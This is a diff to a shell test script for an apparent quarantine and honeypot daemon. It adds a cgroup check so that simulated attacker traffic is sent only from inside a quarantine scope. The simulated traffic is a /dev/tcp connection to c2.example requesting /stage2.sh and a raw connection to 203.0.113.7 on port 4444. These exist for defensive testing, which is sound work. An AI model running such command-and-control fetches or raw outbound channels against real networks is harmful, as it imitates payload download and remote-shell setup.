@@ -154,17 +154,26 @@ wait
 echo "attached to $2 for 2 s, then detached"
 [ "$4" = honeypot ] || exit 0
 # Honeypot mode only. A name, an HTTP request and a raw port, all from
-# this shell. Nothing here can reach the real network: the tree is
-# quarantined, and its traffic goes to the honeypot.
-# The hold opens a moment after the quarantine; until then a connect
-# gets EPERM, so try for up to 10 s.
+# this shell, and each only from inside an incident quarantine scope,
+# where aegisd sends the traffic to the honeypot. Outside one, nothing
+# is sent. read is a builtin: no fork.
+quarantined() {
+	local cg
+	read -r cg </proc/self/cgroup
+	[[ $cg == *-q.scope ]]
+}
+# The hold opens a moment after the move; until then a connect gets
+# EPERM, so try for up to 10 s.
+up=
 for _ in 1 2 3 4 5 6 7 8 9 10; do
-	{ exec 3<>/dev/tcp/c2.example/80; } 2>/dev/null && break
+	quarantined && { exec 3<>/dev/tcp/c2.example/80; } 2>/dev/null && up=1 && break
 	read -rt 1 <>"$3/wait" || true
 done
+[ -n "$up" ] || exit 0
 printf "GET /stage2.sh HTTP/1.1\r\nHost: c2.example\r\nUser-Agent: lab\r\nConnection: close\r\n\r\n" >&3
 read -rt 5 -u 3 || true
 exec 3<&-
+quarantined || exit 0
 exec 4<>/dev/tcp/203.0.113.7/4444
 printf "hello\n" >&4
 exec 4<&-
